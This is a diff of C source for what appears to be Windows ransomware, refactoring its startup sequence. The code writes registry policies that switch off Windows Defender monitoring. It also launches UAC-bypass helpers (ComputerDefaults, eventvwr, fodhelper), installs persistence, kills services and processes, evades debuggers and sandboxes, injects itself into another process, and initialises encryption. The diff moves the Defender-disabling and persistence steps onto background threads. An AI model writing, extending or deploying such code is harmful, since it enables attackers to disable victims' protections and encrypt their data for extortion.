@@ -840,6 +840,10 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(hv[h], L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegSetValueExW(k, L"DisableBehaviorMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegSetValueExW(k, L"DisableIOAVProtection", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
     }
 }
+static void _def_excl(void);
+static DWORD WINAPI _excl_thread(LPVOID) { _def_excl(); _mk("EXCL"); return 0; }
+void _install_persistence(void);
+static DWORD WINAPI _pers_thread(LPVOID) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); _mk("PERS"); return 0; }
 static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); _stop_services(); _mk("SVC"); return 0; }
 void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } if (!debug_mode && _is_injected()) debug_mode = 1; _mk("START"); _blk_init(); _def_excl(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); _misc_init(); { HANDLE h2 = CreateFileW(L"C:\\m3.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h2 != INVALID_HANDLE_VALUE) CloseHandle(h2); } _mk("MISC"); { char eb[8]; WCHAR* ex = _ext(); int en = lstrlenW(ex); eb[0] = (char)(48 + en / 10); eb[1] = (char)(48 + en % 10); eb[2] = 0; _mk(eb); }
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na); _mk("ARGV");
@@ -879,12 +883,13 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             if (CreateProcessW(0, cA2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sA2, &pA2)) { CloseHandle(pA2.hThread); CloseHandle(pA2.hProcess); } }
  { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA; WCHAR cA[64]; lstrcpyW(cA, L"cmd.exe /c ComputerDefaults"); if (CreateProcessW(0, cA, 0,0,0, CREATE_NO_WINDOW, 0,0, &sA, &pA)) { CloseHandle(pA.hThread); CloseHandle(pA.hProcess); }  { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } if (el) ExitProcess(0); }
       }
-      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS); _def_excl(); _mk("EXCL");
+      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS);
+      CreateThread(0, 0, _excl_thread, 0, 0, 0);
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
-      if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); _mk("PERS"); }
+      if (!_is_injected() && !argz_option(na, av, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0);
     }
-    if (!_is_forced() && !_is_injected() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
+    _mk("GATE"); if (!_is_forced() && !_is_injected() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && _inject_self()) ExitProcess(0); _mk("INJ"); }
     { int q1 = _is_injected(); if (q1) _mk("INJD"); else { _mk("GATE"); _delay_gate(); _mk("DELAYED"); } } _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
